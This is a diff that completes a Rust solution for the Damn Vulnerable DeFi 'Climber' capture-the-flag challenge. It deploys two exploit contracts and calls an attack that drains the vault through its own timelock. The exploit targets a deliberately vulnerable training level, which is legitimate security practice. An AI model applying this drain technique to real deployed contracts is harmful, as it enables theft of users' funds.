@@ -1,17 +1,20 @@
-//! Solution scaffold for DVD — Climber.
+//! Damn Vulnerable DeFi — Climber.
 //!
-//! Goal: Empty the vault and send 10,000,000 DVT to the recovery account
-//! (target.recovery).
-//!
-//! Contracts:
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/climber/ClimberVault.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/climber/ClimberTimelock.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/climber/ClimberTimelockBase.sol
-//! https://github.com/OpenZeppelin/openzeppelin-contracts/blob/acd4ff74de833399287ed6b31b4debf6b2b35527/contracts/proxy/ERC1967/ERC1967Proxy.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/DamnValuableToken.sol
+//! Drain the vault through its own timelock.
 
 use ctf::Actor;
 use ctf::ethereum::damn_vulnerable_defi::climber::*;
+
+alloy::sol!(
+    #[sol(rpc)]
+    ClimberExploit,
+    "out/DvdClimber.sol/ClimberExploit.json"
+);
+alloy::sol!(
+    #[sol(rpc)]
+    ClimberVaultExploit,
+    "out/DvdClimber.sol/ClimberVaultExploit.json"
+);
 
 pub struct Exploit;
 
@@ -24,8 +27,23 @@ impl ctf::Exploit for Exploit {
         target: &Target,
         offender: &Actor,
     ) -> eyre::Result<()> {
-        let _ = (target, offender);
-        // TODO: exploit the level
+        let setup = crate::clanker::roles()?;
+        let provider = setup.provider().clone();
+        let replacement = ClimberVaultExploit::deploy(provider.clone()).await?;
+        let exploit = ClimberExploit::deploy(provider.clone()).await?;
+        exploit
+            .attack(
+                target.timelock,
+                target.address,
+                target.token,
+                target.recovery,
+                *replacement.address(),
+            )
+            .from(offender.address())
+            .send()
+            .await?
+            .watch()
+            .await?;
         Ok(())
     }
 }
